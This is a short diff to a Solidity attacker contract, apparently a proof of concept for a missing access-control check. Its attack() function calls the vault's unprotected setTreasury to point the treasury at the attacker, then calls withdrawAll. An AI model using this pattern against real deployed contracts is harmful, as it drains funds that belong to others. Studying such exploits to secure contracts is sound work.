@@ -2,6 +2,7 @@
 pragma solidity ^0.8.13;
 
 interface IAccessControlVault {
+    function setTreasury(address newTreasury) external;
     function withdrawAll() external;
 }
 
@@ -13,6 +14,7 @@ contract AccessControlAttacker {
     }
 
     function attack() external {
+        vault.setTreasury(address(this));
         vault.withdrawAll();
     }
 
